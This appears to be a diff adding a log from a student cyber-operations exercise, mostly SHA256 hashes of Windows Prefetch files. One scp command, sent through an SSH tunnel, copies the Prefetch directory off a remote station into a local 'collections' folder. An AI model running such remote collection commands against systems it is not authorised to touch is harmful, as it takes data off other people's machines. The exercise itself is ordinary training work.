+    SHA256 hash of SECURITYHEALTHSYSTRAY.EXE-E527A4AE.pf:
+    5fed03e921b7c5d1c5fbef8e6b42b9b7c2ff5177528a69c2ea8f89414229108c
+    SHA256 hash of SETTINGSYNCHOST.EXE-0130E42A.pf:
+    b3012ee89e408cd4111a0d351d37d2b6a09151be96d7735b73fc73ff9e4ad6fa
+    SHA256 hash of SFTP-SERVER.EXE-ED22A4DE.pf:
+    92b864ec04eec9af92b27efda96a6eb28abb978b920d0e4db91ebccc09952e5d
+    SHA256 hash of SGRMBROKER.EXE-32481FEB.pf:
+    12c5b0be7f9ab1398825ffc03d28745bbec63efc73c2ad9041d7bf572e53c930
+    SHA256 hash of SHELLEXPERIENCEHOST.EXE-B3EF1F80.pf:
+    438374ca79871d7a776851fcb5de4efaa2e3637185f38ed68bfc335acf128225
+    SHA256 hash of SHUTDOWN.EXE-1692B741.pf:
+    ad196cb79755134ccbb2fae8fe4b5edd60a4d318b1b7dc1280d95c100be89e47
+    SHA256 hash of SIHCLIENT.EXE-98C47F6C.pf:
+    9d71782349a3226a86342a8ac8b80f395f3b1e33e961cae4fd489a54610e3763
+    SHA256 hash of SIHOST.EXE-115B507F.pf:
+    e09b94b8ac2b80019ca9aea80ae36b77446bb0a56fd630794e3903bc03838544
+    SHA256 hash of SLUI.EXE-3E441AEE.pf:
+    1f8d3990d86d163acf6472b189f9ec69d81b18326f1c45469337a12daddb9351
+    SHA256 hash of SMARTSCREEN.EXE-EACC1250.pf:
+    047b39a6deef7a990d243d34779c7afe91db6ff7804b58a1af2a3126ae039b2e
+    SHA256 hash of SPPEXTCOMOBJ.EXE-7D45A1AB.pf:
+    4dbf9c56989216f5906cd01ef53ccc1461a11aff036aa88bfbc463fad69d207d
+    SHA256 hash of SPPSVC.EXE-96070FE0.pf:
+    e9a90849f0814c937c84a64ed477ac33dd32ac4add1a702c61a7f9d740208d23
+    SHA256 hash of SSH-KEYGEN.EXE-7AB2E8A7.pf:
+    216c01fbd482ff0da19cb33b4a9fb80a416ff7106c8e306a9d7b56bd18e627bb
+    SHA256 hash of SSHD.EXE-2B5F0E53.pf:
+    cb86b3017e18dc0fbba02f5137ab442b2f8e91fdea0c2fda71fc4a3944261084
+    SHA256 hash of SVCHOST.EXE-12871F9D.pf:
+    7af192fde45815641fa77234f00e165f1016afbc9c9ab17847fb1d9bc0ba40ab
+    SHA256 hash of SVCHOST.EXE-14758CE1.pf:
+    7cea7386e6637ae564b752d8c736484f7174bedbcf6321d75e5d59709336f76d
+    SHA256 hash of SVCHOST.EXE-18945D0A.pf:
+    7fb9d837d702e3297f600e5d0fc1a82292f8bc16d97a5257a1d5ff76a330391c
+    SHA256 hash of SVCHOST.EXE-1A7CA621.pf:
+    d0456a53c8bf0f6b9f4a6a951373a7dc3e9fb54e62494947866ae3fa4169afb1
+    SHA256 hash of SVCHOST.EXE-1C33C471.pf:
+    83ffd1d8ea68e9c6b3f05c31fd1dc955f2c155a17e8f529d51bfc9e8b8cf2007
+    SHA256 hash of SVCHOST.EXE-346C7F6F.pf:
+    b83e5086f8ba36283c421f4b84ce28640688254c08aab581d9111faa1446282c
+    SHA256 hash of SVCHOST.EXE-38C6A0A6.pf:
+    6686e04edca31990beac361e99297fb8bab43d722bf254b6a8f04e53684b4525
+    SHA256 hash of SVCHOST.EXE-473F5CDC.pf:
+    a81b8c524e6a543a24ff7ef089a238f3759458c0d3eb1bf12e692dd11ef4bfa8
+    SHA256 hash of SVCHOST.EXE-47D06EA1.pf:
+    251589919ab81cea77d35d6c74bf0d55270c68857253869f9c0261d52b7e3048
+    SHA256 hash of SVCHOST.EXE-47E93A69.pf:
+    e67e3b5d8675f4f766557865cb73719dba0ed29d834f6f5ee0483ebfeaed6e5f
+    SHA256 hash of SVCHOST.EXE-47F05ECE.pf:
+    090b8da9901142cf443003c44639a5b7d0f459b3f42b583bf97a683cbcfb4da3
+    SHA256 hash of SVCHOST.EXE-509E2EBB.pf:
+    4d98d9de9f59ca8862cc2ae7a510d51f4eda1ef5d2a45efa2851ed98257c49c6
+    SHA256 hash of SVCHOST.EXE-59FCA34B.pf:
+    81eaf6a04f24058202328321f1fd80c7bfb61c2ceec869fb1e007f70973e5c7b
+    SHA256 hash of SVCHOST.EXE-67EC2DA7.pf:
+    f27905262f9654b9360d8dfe6121b885aca2ace7c8b31c994c8533cdb32323eb
+    SHA256 hash of SVCHOST.EXE-6A249820.pf:
+    8105341d001de564fca3c6820b438c52b6f9a78304418061a590e3454d95c9b1
+    SHA256 hash of SVCHOST.EXE-6E1A6101.pf:
+    8876e58c6870e0063e9b78bd92d72232343967599e6cf42d891ca8426fcc4e62
+    SHA256 hash of SVCHOST.EXE-6E285CB9.pf:
+    87fa23481db9aba324fb721446c31b33f6986923d77b017e79a58a48cec0befe
+    SHA256 hash of SVCHOST.EXE-74450C2F.pf:
+    f46b5c1f4a8107c7647cc8d1ae3a4a498e8a5f4b020ac21f26cb274a593ca9c9
+    SHA256 hash of SVCHOST.EXE-8C0617FB.pf:
+    cbfe0574e2f3aa4612766529416b8b15db613c1236e104c6f79e927068ffef76
+    SHA256 hash of SVCHOST.EXE-8C737072.pf:
+    07289b2531c7713bb7d5f17c0e93573ed7e01e64161ceb074e277e774e480747
+    SHA256 hash of SVCHOST.EXE-974DACA0.pf:
+    99dd04128b2218e8614f31b0f433c20addd0077985ac8a827216e58c25b2d2ee
+    SHA256 hash of SVCHOST.EXE-9BA3717F.pf:
+    3afe08d351497fd478c229a9992e1f03ab810b76bbce7b658a5f8956bcc5459f
+    SHA256 hash of SVCHOST.EXE-9EC0735B.pf:
+    35619ef077b49a8a72bd32f2bf6cccdd0947e0d8482aa96c0572201cf6b4c17b
+    SHA256 hash of SVCHOST.EXE-9F82877C.pf:
+    129bd0d5a66fa344326c82c686a7a82de02cabafd066f8933f092aff2b8642f4
+    SHA256 hash of SVCHOST.EXE-A51AB87E.pf:
+    29ef7782923cfe41c52b4c57824113d48e39e148280078995eedcc59871d5397
+    SHA256 hash of SVCHOST.EXE-BF3D5CA5.pf:
+    c4776bc8e6bae1218be2aacbeacaebb2bc46453759b3b486cfe81c2b8990a584
+    SHA256 hash of SVCHOST.EXE-C9E3B372.pf:
+    078b137bd2db13ba0d5667b7e3deb59bd73ebbf634d4a338eff8d715bd2b2abc
+    SHA256 hash of SVCHOST.EXE-D0F686CF.pf:
+    f70aa9596359aeea90376f5dcc18a33c68859b74bb516e111c964acb2919a3a5
+    SHA256 hash of SVCHOST.EXE-D1834105.pf:
+    af43015e6a8ba499097ac45bf30d5b10431373ac055ccf7b574ce16e2777297e
+    SHA256 hash of SVCHOST.EXE-D23C24EB.pf:
+    3d50d9f55a9b31b8c216066e27f02e7246da80dadbfaf2c7dc9ed233a67590a4
+    SHA256 hash of SVCHOST.EXE-DAF72364.pf:
+    361e2072648f5c91deefe78e981a60cec4eb6b95f2be29b59508844ba6a297ef
+    SHA256 hash of SVCHOST.EXE-DB425447.pf:
+    68516e7315c055cb8516455be6c33f8eec4322cdd880be7669a347fa65ba51cf
+    SHA256 hash of SVCHOST.EXE-F0617438.pf:
+    947b7a85a3dba9ab2503440e6b40e9dd57a586b0fb2e023b62865f7846cb1d74
+    SHA256 hash of SVCHOST.EXE-F2871C3E.pf:
+    62b53d55df0c74398eb10ca58b31d32a7ce7af47c5568519163ab4f6b81ee871
+    SHA256 hash of SVCHOST.EXE-F630A562.pf:
+    f27fd641238b76f1ca51435faff698708d64239c4754d5780ac370e70d215738
+    SHA256 hash of SVCHOST.EXE-F8604993.pf:
+    4b5bb7da33a7ddde778d6b52d875f2d6f326c65051492f099ae5dd346226d2b0
+    SHA256 hash of SVCHOST.EXE-FF256082.pf:
+    bc7e2e257c413ab96c94902be3a3bd7b3d43c80010890bcfca94d0ddf615394c
+    SHA256 hash of SYSTEMINFO.EXE-3EAAF1C2.pf:
+    5bd185f1c96fe88efdb37f8ffcb21989e0212a8f0f11286a6bcb949ce7bf59fa
+    SHA256 hash of SYSTEMSETTINGS.EXE-BE0858C5.pf:
+    a19fc33733f736b92ad38843f3720737a6c39e0656b676ffb27fd973c7f3c573
+    SHA256 hash of SYSTEMSETTINGSADMINFLOWS.EXE-F74198E7.pf:
+    170e1e5fef24933d9cdf1225eac4786d7848db5d3ed83b1221c2e9b9d549b160
+    SHA256 hash of TASKHOSTW.EXE-2E5D4B75.pf:
+    698050c986805482cd2ff702cd7fad0ddd2fcc3b29c217179f98f26a15ad83b7
+    SHA256 hash of TASKLIST.EXE-F58BCF08.pf:
+    68d4490568cdb438e8ff162224dd072026009d05e6a98534ab5fbd6bc0cb8bfd
+    SHA256 hash of TIWORKER.EXE-73DD0A98.pf:
+    e1909be7f72beafd67da6b7cfc004b254a36e09fb928a014290705b5b24b9f38
+    SHA256 hash of TREE.COM-6E1D216E.pf:
+    9cf29a45e3c8826cead1d3bc8ed8021eb504127e82b79c188e1f29ddece34957
+    SHA256 hash of TRUSTEDINSTALLER.EXE-766EFF52.pf:
+    a5a016a40d4d32dbb8e140e7ea6567ed65d71f1aaba3fb46d620f53167697859
+    SHA256 hash of UPFC.EXE-89D4FAEB.pf:
+    d1dc53ba1326709c8e8b40c19dc4fd6567abf226e9e0a20259fa503f3258af8f
+    SHA256 hash of VMTOOLSD.EXE-90328040.pf:
+    1ff15dd8180e0a3d855029a8507b939d0b0be673a44dcbece08cf2f1809c8787
+    SHA256 hash of VMWARERESOLUTIONSET.EXE-38A925F2.pf:
+    9d71e2d8affca645ba115cba507fe383e28fd3305ef7012e9a5a48d76d01b0b1
+    SHA256 hash of VSSVC.EXE-6C8F0C66.pf:
+    4016f67dcc38a527dd1b18c0a2e8755b2c05a4f5f615b17e1a5aa695ebc97b7c
+    SHA256 hash of WAASMEDICAGENT.EXE-F5A0D296.pf:
+    676498f5e9dd48a089d9650ef2736c568e4f7eb1c3212be46cfccac5ddb2eca1
+    SHA256 hash of WERFAULT.EXE-661188F3.pf:
+    026de773486ad5f28838ea5756c63b843009b43f0fe73d18adac63ea08b97e3b
+    SHA256 hash of WEVTUTIL.EXE-1E154F39.pf:
+    50702ec6a98268de6f76ef8a60c8e7deb012c4b82dc5ceb70e2a14a5650f8e5e
+    SHA256 hash of WHERE.EXE-8DCB25CC.pf:
+    a7ddfb9325f9405f137a8fe4af9c73bfd192f43664dd31ee48c592b97f1cc132
+    SHA256 hash of WHOAMI.EXE-9D378AFE.pf:
+    ca9108fd90927d3191fd9450a639bd6bd7deb770873949a5e84041f758dbd004
+    SHA256 hash of WINSAT.EXE-C345C80B.pf:
+    bbe5b801f851a61b01bd57995cfdc668404f3114f4aab1d4eaf697e58fc73595
+    SHA256 hash of WLRMDR.EXE-A7C36FDD.pf:
+    70afd7a9c3fcc35df333c42d5e5774525714ba42465a56e274124b3c08f94e27
+    SHA256 hash of WMIADAP.EXE-BB21CD77.pf:
+    a239605406b03011fa415053db1dcce39e0d7e21aa2c76f4b634faba0a8b34ea
+    SHA256 hash of WMIAPSRV.EXE-FC8436DD.pf:
+    f65d7689c73677db36358265886f3e95184d79ec2f1627453ca73d98d16d8443
+    SHA256 hash of WMIC.EXE-98223A30.pf:
+    fbef8d7d2d7c0035c5624b025e323a6d4e3daf407e16bb8d1b83f326eac563ad
+    SHA256 hash of WMIPRVSE.EXE-E8B8DD29.pf:
+    5c1ead167d8e5d78a61b4398333f941c4b7599c7deaf1c0d396594f78cc67403
+    SHA256 hash of WWAHOST.EXE-C833417E.pf:
+    78adab47db54ed5b359a3b762c9671c20879a7fd5cf5c4c2662497a6e542f998
+=== END HASHES (237)===
+
+scp -r -o "ControlPath=/tmp/t2.ssh" student13@127.0.0.1:'C:/Windows/Prefetch' ~/opstuff/ops/student13_23-09-26_HH8/collections
+Files pulled: 2026-09-23 13:15:46--
+
+=== Prefetch HASHES on station (865)===
+0fa724e3a14fea415a12aca9866d9f6d0b4526a4315e2ddf64c2ec32f68f0978  AgAppLaunch.db
+b91f5803d123dfc5d240e4c0bc8002d564183afef060d855e37674bf8c245ac5  AgGlFaultHistory.db
+cb1b70969a25ac1dc814ef9a59ffbd8b8ed8d07b12d4b4cf4bccf9c073b08744  AgGlFgAppHistory.db
+41d6ec1e8d582198d38c5fd895e85518073a0848180eed2e65eb5dc9d134d13f  AgGlGlobalHistory.db
+faa9b34027aa2ed78505aa4037e6b8f6ffa04830217f3b8f05e49516ceab9fd9  AgGlUAD_P_S-1-5-21-50935863-1307084657-2954800454-500.db
+74e23c2c0a30f5cd6f2f9e643bd8acd6c88592b69fcda49d1f3c16e44503e0bd  AgGlUAD_S-1-5-21-50935863-1307084657-2954800454-500.db
+caca2e3e24fccb5ecc1a56f8c2b7f6bd4b9d9548dd1a3aaec7872cd0b6aaeab7  AgRobust.db
+e579ce4515fab40492f219a6a533020d6655be0592f3c05d7b421328bd90b285  APPLICATIONFRAMEHOST.EXE-8CE9A1EE.pf
+dd77af7e8ea8cb4d92fa3fc2090d1f8a39332974a71ce2440cd087611142d965  ARP.EXE-ED14DF84.pf
+fad49023b83fcdd076f87b50623c91125da4e2cde7ee965360292821d56382e5  AUDITPOL.EXE-2D4A3037.pf
+3c2f77d096c08824a782e8c5c1657280d1195b47af3810c5b727784425aba014  AVIRA.OE.SETUP.BUNDLE.EXE-D539EA99.pf
+ded23892920092497bf58032c1703cf76818c54b03d70fe2de5deaa90e10990c  AVIRA.OE.SETUP.PREREQUISITES.-8E18DDCA.pf
+f047afec2ffc9e37be67c9a88084a1d2809a840e67e58d0c73479510acf6c93b  AVIRA.SERVICEHOST.EXE-A3EF82CB.pf
+9457b6817a7a34aac8c1189bb17c6b854d4fd82712d838d6c342b5780fd5d028  AVIRA.SYSTRAY.EXE-C50E5413.pf
+e999038d5ff4da649f069dbca70b3535dd41454494af85c4ea5d4a7dbd72a2c7  BACKGROUNDTASKHOST.EXE-05A8BF9D.pf
+68b8e46f1d368ec4ac01c71ba81805e6fe45e0ef6d2ef624e53016d215fc5294  BACKGROUNDTASKHOST.EXE-09FABB87.pf
+bd0c975c739d5b3fc3c09af72361094df202d818f4f6fdd2c86fe5c0902560c0  BACKGROUNDTASKHOST.EXE-180BAA32.pf
+e9c723c3cbdceb4c46afdffd30a1079f22133bd54984b1ae4db1453b77848bcd  BACKGROUNDTRANSFERHOST.EXE-621DBAF8.pf
+03a89cb5cd55e39afd03faf60ad27d4f341d8fded9acb81d5e54e937650a69df  BACKGROUNDTRANSFERHOST.EXE-B35EA491.pf
+6fbd90817ba45f95e3369b7038095329e4704042ba889abbbde5205d290774b0  cadrespri.7db
+f4685ee34242f27ec3e053e83e1903076b58b4603047399f50c43ac2f8920876  CERTUTIL.EXE-28F1E0C1.pf
+31dbbc1a2ed51fa1607c64ebc6fd742435acc7b6e92a0593be212fece78eebd5  CMD.EXE-0BD30981.pf
+1dd0a9ef1834d72708aaa1d224cf90e909cbae581edce22f6a1a062833596e77  COMPATTELRUNNER.EXE-B7A68ECC.pf
+49c5fdba2da4579f8e74c100ac03e05c93b095a6617694cb283c68753eed4fb8  COMPPKGSRV.EXE-4780F0C1.pf
+996cb14a21ca5576723c543f1730795412326e718815cce376931ac65158a71c  CONHOST.EXE-0C6456FB.pf
+5cbaa63415d1dca04c3e3149690078323920240f997bd3b80ad71ca45c50750c  CSCRIPT.EXE-BF1500E5.pf
+810e179d3e5b0182862c59d838727a22d407611d0e3faeabf643099da68202a0  CURL.EXE-669CD8D3.pf
+f793bf34937d75a23c23db0d87977a3875077824224d2d6ac1a4ed73a3734553  DEFRAG.EXE-3D9E8D72.pf
+7b16bc432733c8a975e32723eccdf592cecd8f9f70e9e4859f8817998afa077c  DLLHOST.EXE-15CDDA9C.pf
+dbc6a6ae7e70e67cd4998c9db592315f6ddd3ff126ad8738fbd4b45ecf899a96  DLLHOST.EXE-4427C062.pf
+aafb6dc87a7038462a6eb69dc0fb11255b720719606eb48660ec6225899ab90e  DLLHOST.EXE-4B6CB38A.pf
+bf452aedc4054b265b45ab9edd4fc96b921902825b3a99088527d3005d338e7d  DLLHOST.EXE-6389524F.pf
+da000cf5e78da420aef69c2baa2c370b41951f48e2283d30633379dd6cded6af  DLLHOST.EXE-E9BDD97B.pf
+2ed18684fe94b8c9d72de35336bc453e361ecc0f4215a56d65798a350c2f003d  DOSKEY.EXE-F8EE0DC8.pf
+6f50c5228af20410bb04805695804515ad9a176728cadc8cff63d9716e020d86  DRIVERQUERY.EXE-7993C987.pf
+c44f0d9328f7b1cac1ae1de96d8390e0e6520530f8e8772e51d7c1a96258412c  dynrespri.7db
+0d1e3b72910d8a28e76507deb78a130ee22198db9b8905f18770f0e9596359fb  EVENTVWR.EXE-1632B85A.pf
+198272393096b9a06333116ccacb347ca7a2de9a3fbf02760e744ab4d3dc155d  FIND.EXE-AE190082.pf
+cd763b3ad4026d9a7aec32ae1a0543739b2b620f18d9eaf893fae3faa83898bd  FINDSTR.EXE-1BC2295F.pf
+9e521197af7af822bf94d781b0fdafe66d6fb4cd0e261a08abe7659fc21ab9d8  FSQUIRT.EXE-A8FF1DEB.pf
+56a249ef795e7bb2a11840889214b01987dc3abdd974a4ab495c5a298f0be960  FSUTIL.EXE-0B55CC80.pf
+67597bfa8a8797c2887042b687f1015c98857dd0bef43a00e1311f9a257c9238  GROOVEMONITOR.EXE-3F687A01.pf
+272846fa001e1dc2fecd058364fce81ee01dacb089851c91a0d7f10e29b34623  HELP.EXE-7FE9927B.pf
+0d1779a4d320aab4a1a578c3d71e97c5430762add1c19e054972ef57de2dbcd5  HELP.EXE-C8A32D6D.pf
+daf797e3427ed827124a40e23ba0640358836859fd8925e2bef211306f8dc64f  HOSTNAME.EXE-03A2F198.pf
+161133e2faec4468a700c12c7a28538e63762e82f39be333dc2f2d7a8ff160ac  IDENTITY_HELPER.EXE-17415283.pf
+b92c9b72e83cb040b597b2ff2fe2fa15889da390972252aa247ecc0f7e14e1c9  IEXPLORE.EXE-058FE8F5.pf
+6fd31591a66e37c5159fba9fb5907a791d2df2023ce95bc9ce6f332a10d89779  IEXPLORE.EXE-A033F7A2.pf
+d601abd00dbcb9c304574b27f2ac0902b7c89bce3db82814dce50b48ba17598c  IPCONFIG.EXE-BFEC2AD0.pf
+6a8870f46d369c9b5266d671e5c8cb5a38849851109f3eb9e6b494524af82040  Layout.ini
+c90efbe13ec58857f8f6708e61ed7eba90df5f978a7ed3be3bca2f636942926d  LOCALBRIDGE.EXE-60F55773.pf
+80e0706bf350125a21f8e96fee7319b66d9feed4c1af4633483b23efc32ae998  LOGONUI.EXE-F639BD7E.pf
+0dd1b89f4b747315bc5759875ceb09fadf043200236942648a0a23cd8dd3e448  MAKECAB.EXE-FC3CBE21.pf
+b01df366c3aa647d2e24f98035346b9c396e6cf2459c731a9aed35ab1204a136  MICROSOFTEDGEUPDATE.EXE-7A595326.pf
+bb0ef0cd2d8bde0aed2ff8486ec0422bf41f948bc826e66126eb23e9be97f851  MMC.EXE-F2F3F4A4.pf
+4e6b5b8d911a1becd2a2e1c6840683b9265bdfbea91d3b468c935f1e8fbf5fa1  MOBSYNC.EXE-B307E1CC.pf
+60ee7ac44cfbd7ab83e58f70bea728d0ebbfe2b642d780367930a5009c9c9bf9  MORE.COM-336C72ED.pf
+da1e2b9e1a31e69937a70582d52fe1f9f92732feac0455443a22345b32ff889d  MOUSOCOREWORKER.EXE-4429AC2B.pf
+e054e8a0cd43717085a70a1eaa48c725cc3b470842a868e7c35ffd66055793df  MPCMDRUN.EXE-2C9109F9.pf
+1ada05ed96ac1a710045ad795f3218cd69e3252985cda6ba1ae4f8e625d731fc  MSCORSVW.EXE-16B291C4.pf
+607970d7306627dd28aa15a788c8a70b4ac1ad34f6833ea188551b8bd75411dc  MSCORSVW.EXE-8CE1A322.pf
+d6c0701c6b3d46e874fa88bd08c7352d2f6105903edb11b50191acb28fb58cd8  MSEDGE.EXE-37D25F9A.pf
+c9c1362bd1b3d144efd79301a34d87af04314e7fc2997e3e4d5f60f4ef99aa84  MSEDGE.EXE-37D25F9B.pf
+d55e1d47be3467fc822cf3347e63fc9e413979d6cca37a36590c081efc201850  MSEDGE.EXE-37D25F9C.pf
+3f9e17bc7daddd4235e73b5286a5c8ce2e285ec42910203b2335f378cf2a4549  MSEDGE.EXE-37D25F9D.pf
+a31a25d3e0a3adf3bd7f38c0621869c9efdb442980cd674fc89e571496df7059  MSEDGE.EXE-37D25FA1.pf
+159ba2674902547bf7b29e79e87c4ca4d25e8eeb54d5dc94f2b0678995d759c6  MSEDGE.EXE-37D25FA2.pf
+64e09ce9f4d893e76bd1ca18ef89e3521588f5c28116ab7229e825676cdd5151  MSIEXEC.EXE-8FFB1633.pf
+1dbdb7b369abbbf71b3d2b9dc544bd2449538df4c9ac58f6b29137a119758e2d  MSIEXEC.EXE-CDBFC0F7.pf
+12dc88d3983c306329974684677c4ef0fb43eef331fd99f23e7ff69d47dd6016  NBTSTAT.EXE-716BD835.pf
+69fa4365226fbde48e0e55eb822f98d864aa49640f2133a8af91d9857fb0b365  NET1.EXE-509326A5.pf
+37338efb35fd4a91ce67d6c762dea2fd181d27f2d6ba85db7d566fbc4d1a6cac  NET.EXE-A0964F30.pf
+01de631aa4d62a5d8fc5034248b3f90fdc4a5121c18a67475a088af0cbf44efc  NETSH.EXE-A596235F.pf
+439113dbda82e98376438c83d216a43e3ca78011a176c1278e0869cf669b4b0a  NETSTAT.EXE-47804A0C.pf
+04749d865ffb500356c354c8d43588e8739135f60f2a274b39aa774bd31ae028  NGEN.EXE-4A8DA13E.pf
+a6aff5a324d960cf3d8b0cb9803833fd1adadf0c0095210a813c719e7c550fef  NGEN.EXE-734C6620.pf
+ecb2216dbfc6107e9bda2ed08d38fa01a60b095686fe1d250512e407a5ef0006  NGENTASK.EXE-0E6CEC17.pf
+92fa73e4aaa2675d6c7eddf887d16948f90b33b6edcb88a55a0aa083bec0eb8f  NGENTASK.EXE-849BFD75.pf
+89b0471e7cf7a91713c670863fc8c2788ad6da28fe0a073e426ea763d886ad3c  NORTON1.EXE-F302692B.pf
+c426ec55b606ae534459b338f7605a39519f0b94d34d15d3772903fe16567607  NORTON.EXE-2A206FB9.pf
+2f871b7c391e7a3b58faa239d68e9958462e2142d827647a2b24e4c0e3f99982  NORTON.EXE-AF7A8726.pf
+3063d7c886d78dc568b08aaba470330e64b61499d7283042de1cb805f980524e  NOTEPAD.EXE-C5670914.pf
+9b28ad78fa0e09e29261de251ea7f279a96d12542199d1a62eafa2023ada41df  OPENWITH.EXE-8B50D58B.pf
+8f678b7e7497a2f39409a9883514531a198e3e10b15844b096eb066b6aa7cbac  Op-MSEDGE.EXE-37D25F9A-00000001.pf
+cb03ea82011537c1212b7c31f9f6c71d07b5b813f8215d8e60d04c5c63f49e5d  PfPre_820829b9.mkd
+0247e9799198237564da7243229a87f1892c7bde4c11ecb50191cc4b7249f8c6  PfSvPerfStats.bin
+239f075e199db868320c78b514624e6bd72ff4ee9492c21511f21087fa80571e  PING.EXE-4A8A6853.pf
+d15a78484f0e9efa672f3bfb2f544c0ff75d533e5c2c6c98b5ba84526f38ff82  POWERSHELL.EXE-CA1AE517.pf
+c229d87dff59df524798bccf1408b2553a035cebbec1729e7e7ef9ce86ef4d6e  POWERSHELL_ISE.EXE-C4180667.pf
+c50d6080b57a81d3b34907b5819b5ae8700c0933fdd27038c8dc5b4010aec09a  QUERY.EXE-EA64B25B.pf
+1021e1093299ac75ce7bf7186fd78019ab6166c2036eb8b47f245e9317fc5079  QUSER.EXE-4A36AD85.pf
+4d9bc391c638e1aeed03cc4975ccdea57801c167e56b133b73501f975a58452f  REG.EXE-A93A1343.pf
+721809b579e9081feef5c069744f52526fa1a0cd4bd0fee6b74451205b9ada1b  ResPriHMStaticDb.ebd
+92f95fcbcb763648fa72a653df9f3486d950df8e36737b3608b32914d2485563  ROUTE.EXE-121C5018.pf
+9bb3ad88f9eda1ef3f537f9271308efa5e68075a20fcdacc9a966d825632aa23  RUBY.EXE-9D1E4D82.pf
+20b1c71bdbfa101676bb09458b743e0ca8ea38e373ae7e60d05423bca08cf19e  RUNDLL32.EXE-03866114.pf
+bed43671fe4d589d3cd0785324756a9ef313ddc25ded19b32724f1c5bb23d70f  RUNDLL32.EXE-1658ACF9.pf
+9ca73b6b4f954c8d1ea9a579c308e69ff85d2416b2c3413fa8d7c85f40243623  RUNDLL32.EXE-296D67D4.pf
+2d783a169621bd11670dbdd8780522c52459b13788cbeaa7729558acc4bcf2ff  RUNDLL32.EXE-38012869.pf
+ea63a791e9d1ebb5a2c5d848ce47604ecc37174f7d01165f44568b6635489cad  RUNDLL32.EXE-387E8DAF.pf
+93178e2743ca10f9eed283b95136e4a248e1694ac2aae3a0fd2c4f195b896bbf  RUNDLL32.EXE-52A71BD0.pf
+058810129a364ea8b0a59a110c8ae3d7d25f48c2931e5f6029031f389b03d2d7  RUNDLL32.EXE-54F570CA.pf
+ff1c98d45e93f6f13243bf194d331a1fed47e64668d34a8dc2134fe6b2b8abc7  RUNDLL32.EXE-5D8850A4.pf
+797f515a7805b568d3ae7e1ec15876ab2b974870dbf3c8a0e5732b09bb40ee7e  RUNDLL32.EXE-7C58A961.pf
+8a905ce75cd793903ace4b5dc715e35b20b6acb14cd2ad2928034d1b2840d5ef  RUNDLL32.EXE-7EE36254.pf
+d918bc0118276708361cd171618cca378872702c0b7e92a13b3ec8ac513f5b67  RUNDLL32.EXE-80F4F526.pf
+4c20d56bc12a9e74633c9ce1d00aa5b14e5c80944ea0c63d1116268b2099010a  RUNDLL32.EXE-8E3FEA04.pf
+d3ca726f69f0837afff905f558e25f42225c7f2c105bf0cd3c5b88b6fd8db40b  RUNDLL32.EXE-9238B3CE.pf
+08473d6e1ef897fa66c4ecc8943014391dad4ab92df60e4cf23d4d5f916f774f  RUNDLL32.EXE-BB4D6553.pf
+9c918939a64a867d2d602b38d41004b01630b0fcc961677eb44d3fa66d359176  RUNDLL32.EXE-BD303A47.pf
+413c230732a9fa8f51f041bd8d5d0d24df8a4758706f0678644b3f4874dd7b79  RUNDLL32.EXE-BE6019B4.pf
+e8cd0298b3ff5c9ba631ca6c0c6336d5b743c237212388c8b1018418f9a62618  RUNDLL32.EXE-D17A35BB.pf
+e230db013fdaee0d039144eb8924dc97b75dd1b9397bf6758072fc02d08820dc  RUNDLL32.EXE-F91DEC2D.pf
+237e7981be7e98324a140a23c694b839ebc6c929bc4dce1ced972b2b614b07ad  RUNDLL32.EXE-FDCBB5A1.pf
+c7f3d76640041e62fa046111f102e653d68dd9526ab873b7e606185394ecf998  RUNONCE.EXE-FB4EF753.pf
+6f3e9614eab5c017dc273fc10770de0685f685fca64e7d24504a8d18acf38087  RUNTIMEBROKER.EXE-1163E293.pf
+32b5c13f94a75f2dbce1607645a4ef5f17234300119ef6599aba05805b0f4073  RUNTIMEBROKER.EXE-20710195.pf
+23b7c566bc102128c1706b95a1ba1985d3aaaef45dad37be794e7d5802aa62b2  RUNTIMEBROKER.EXE-67310593.pf
+1a553c2042c62882f79ecd38f54869fcfa6d9a00f887888216903069037ee5f7  RUNTIMEBROKER.EXE-6B574F44.pf
+89396b0761b4227147669e38ad00ea7a0f1c2d8bdfbc9d42b3d73f083b15ccf1  RUNTIMEBROKER.EXE-8439541C.pf
+e90a867339178fec79b488bd2cee3babe9004c44fc0a71ab890de0133d72e454  RUNTIMEBROKER.EXE-97464BA9.pf
+994f7575ebfaf9fa747ca08ec179295184f4a7989afedb192c23e2dedd873e7a  RUNTIMEBROKER.EXE-ABA14073.pf
+ac5086ed032ddd6ac19a345e1074fe070a2dce936e3962e45f280d1c89e490c0  RUNTIMEBROKER.EXE-B324FAB4.pf
+4874a3515dc450bdafc2cfd4ca3a94bf8938d3b4225bbfc722f17d06c992e808  RUNTIMEBROKER.EXE-B99D7653.pf
+085854765e69222ffb1ef0587f8609498618b85e9ccb787dec045552ab9e88ba  RUNTIMEBROKER.EXE-D2EE0952.pf
+6931a81076d27a67d8882b3fcf774dc9adb12b9e6e9dbae228498660762ac63b  SC.EXE-6C4D4413.pf
+1744fda6d5c82d40ff79a1e04407c5223e93fb4abea24272089000c3c09b90a7  SCHTASKS.EXE-8B6144A9.pf
+4c6702a05972baaf9bc7a138c597f78da4334d12af137259f34544885ee1d0bb  SCHTASKS.EXE-DC1676CD.pf
+586ed413623bd4a0c0aeeaa07d60b53a078c05729c6996b4bc7b004f2b4a54f2  SEARCHAPP.EXE-FFB56D03.pf
+07a140d841be5fd50fe2620bd5e841c3a13007cdfbfdf5e2dd23e371550a7d25  SEARCHFILTERHOST.EXE-44162447.pf
+9c3cc01eb5fba86443c8935ad2993c25ea784c68f2024390e1d9b352794cc418  SEARCHPROTOCOLHOST.EXE-69C456C3.pf
+625de4f1f0b813b1c4e64b343fe1ad00a63d2efe111531d1e35e1442ebf3ea41  SECURITYHEALTHHOST.EXE-06344EE9.pf
+d23cb4e630f0d33373a982cef1235b68c9f71845b23ada266dad2eb1925bd0d5  SECURITYHEALTHSERVICE.EXE-91B5FB98.pf
+5fed03e921b7c5d1c5fbef8e6b42b9b7c2ff5177528a69c2ea8f89414229108c  SECURITYHEALTHSYSTRAY.EXE-E527A4AE.pf
+b3012ee89e408cd4111a0d351d37d2b6a09151be96d7735b73fc73ff9e4ad6fa  SETTINGSYNCHOST.EXE-0130E42A.pf
+d292e822c6eab74644bf2f04347205b7abe43882ce25d7dfbe589065d4dff667  SFTP-SERVER.EXE-ED22A4DE.pf
+12c5b0be7f9ab1398825ffc03d28745bbec63efc73c2ad9041d7bf572e53c930  SGRMBROKER.EXE-32481FEB.pf
+438374ca79871d7a776851fcb5de4efaa2e3637185f38ed68bfc335acf128225  SHELLEXPERIENCEHOST.EXE-B3EF1F80.pf
